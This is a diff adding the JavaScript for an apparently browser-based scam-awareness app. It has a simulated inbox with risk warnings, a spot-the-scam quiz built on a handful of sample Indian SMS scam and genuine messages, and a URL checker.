+ const b=d.querySelector(".lk");if(b)b.onclick=()=>{if(s>=30){n2++;$("n2").textContent=n2;pending=us[0];$("gwhy").innerHTML="<b>Risk score "+s+" out of 100.</b> "+esc(r.hits.slice(0,3).map(x=>x[1]).join(", "))+".";$("gate").hidden=false;$("gback").focus()}else{b.textContent="Opened. No warning signs found.";b.disabled=true}};
+ $("inbox").prepend(d)}
+function replay(){clearInterval(timer);$("inbox").innerHTML="";n1=n2=0;$("n1").textContent=$("n2").textContent=0;let i=0;addMsg(...FEED[i++]);timer=setInterval(()=>{if(i>=FEED.length)return clearInterval(timer);addMsg(...FEED[i++])},2200)}
+$("lreplay").onclick=replay;
+$("lsend").onclick=()=>{const v=$("lm").value.trim();if(v){addMsg("You (test)",v);$("lm").value=""}};
+$("gback").onclick=()=>{$("gate").hidden=true};
+$("ggo").onclick=()=>{$("gate").hidden=true;alert("In a real device this would open: "+pending)};
+document.addEventListener("keydown",e=>{if(e.key==="Escape")$("gate").hidden=true});
+
+/* tabs */
+let liveStarted=false;
+document.querySelectorAll("#nav button").forEach(b=>b.onclick=()=>{document.querySelectorAll("#nav button").forEach(x=>x.setAttribute("aria-selected",x===b));document.querySelectorAll(".tab").forEach(s=>s.hidden=s.id!=="t-"+b.dataset.t);if(b.dataset.t==="live"&&!liveStarted){liveStarted=true;replay()}});
+const RM=matchMedia("(prefers-reduced-motion: reduce)").matches,prevL={},_show=show;
+show=function(id,hits,t,marks){_show(id,hits,t,marks);const el=$(id),num=el.querySelector(".score");if(!num)return;
+ const c=el.querySelector(".tag").classList[1],end=+num.textContent;
+ el.querySelectorAll("li").forEach((li,i)=>li.style.setProperty("--i",Math.min(i,8)));
+ if(!RM){const t0=performance.now();(function f(n){const k=Math.min(1,(n-t0)/650);num.textContent=Math.round(end*(1-Math.pow(1-k,3)));if(k<1)requestAnimationFrame(f)})(t0)}
+ if(prevL[id]!==c){prevL[id]=c;el.classList.remove("flash-bad","flash-warn","flash-ok");void el.offsetWidth;el.classList.add("flash-"+c)}};
+/* 6 Game */
+const GAME=[[true,"+91 98200 11223","Dear Customer, your SBI YONO account is suspended. Update KYC now http://yono-sbi-kyc.top/u"],[false,"VM-HDFCBK","Rs 2,500 debited from a/c XX4821 at SWIGGY on 28-Nov. Not you? Call the number on your card."],[true,"+91 70001 22334","Congratulations! You won a lucky draw prize. Claim your reward: https://bit.ly/win-now Do not tell anyone."],[false,"AMZN","Your Amazon order #402 is out for delivery today. Track it in the Amazon app."],[true,"+91 99000 55667","Your electricity will be disconnected tonight. Pay pending bill urgently: http://bescom-pay.top/bill"],[false,"VK-IRCTC","PNR 4521098763 confirmed. Train 12614 departs 22:40 on 30-Nov. Happy journey."],[true,"+44 7700 900555","Earn ₹5000 per day, part-time work from home. Claim joining bonus on WhatsApp."],[false,"VM-HDFCBK","482913 is your OTP for login. Do not share it with anyone. Valid for 10 minutes."]];
+let gset=[],gi=0,gsc=0,gk=0;
+function gstart(){gset=[...GAME].sort(()=>Math.random()-.5);gi=0;gsc=0;gk=0;gnew()}
+function gnew(){const [,f,t]=gset[gi],c=$("gcard");c.classList.remove("msg");void c.offsetWidth;c.className="msg";
+ c.innerHTML=`<div class="mh"><b>${esc(f)}</b><span class="tag ok">incoming</span></div><div>${esc(t)}</div>`;
+ $("gres").innerHTML="";$("gscam").hidden=$("gsafe").hidden=false;$("gnext").hidden=true;$("gnext").textContent="Next message";delete $("gnext").dataset.end;
+ $("gr").textContent=(gi+1)+"/"+gset.length;$("gs").textContent=gsc;$("gk").textContent=gk}
+function gguess(g){const [truth,f,t]=gset[gi],r=full(t),h=r.hits.sort((a,b)=>b[0]-a[0]),s=sc(h),ok=g===truth;
+ if(ok){gk++;gsc+=10+Math.min(gk,5)*2}else gk=0;
+ $("gs").textContent=gsc;$("gk").textContent=gk;
+ $("gcard").innerHTML=`<div class="mh"><b>${esc(f)}</b><span class="tag ${truth?"bad":"ok"}">${truth?"Scam":"Genuine"}</span></div><pre class="hl">${hl(t,r.marks)}</pre>`;
+ $("gres").innerHTML=`<div class="flash-${ok?"ok":"bad"}"><span class="tag ${ok?"ok":"bad"}">${ok?"Correct":"Missed it"}</span> Shield score <b>${s}</b>.</div><ul>${h.length?h.slice(0,3).map((x,i)=>`<li style="--i:${i}"><b>${esc(x[1])}</b><span>${esc(x[2])}</span></li>`).join(""):'<li><span>No warning signs. Genuine messages look boring: no pressure, no odd links.</span></li>'}</ul>`;
+ $("gscam").hidden=$("gsafe").hidden=true;$("gnext").hidden=false}
+$("gscam").onclick=()=>gguess(true);$("gsafe").onclick=()=>gguess(false);
+$("gnext").onclick=()=>{if($("gnext").dataset.end)return gstart();gi++;if(gi<gset.length)return gnew();
+ const rank=gsc>=100?"Fraud-proof. You would stop most scams.":gsc>=60?"Sharp eyed. A few tricks still slip past.":"Keep practising, and try the Live guard tab.";
+ $("gcard").innerHTML=`<div><span class="score">${gsc}</span>points</div><p>${rank}</p>`;$("gres").innerHTML="";$("gnext").textContent="Play again";$("gnext").dataset.end=1};
+gstart();
+$("upaste").onclick=async()=>{try{const t=await navigator.clipboard.readText();$("u").value=t.trim();runUrl()}catch(e){$("anat").innerHTML='<p class="lbl">Clipboard access was blocked here. Tap the box, press and hold, then choose Paste (or press Ctrl+V).</p>';$("u").focus()}};
+$("ucheck").onclick=runUrl;$("uclear").onclick=()=>{$("u").value="";runUrl();$("u").focus()};
+$("u").addEventListener("paste",()=>setTimeout(runUrl,0));$("u").setAttribute("inputmode","url");
+runUrl();
+</script>
+</body>
+</html>
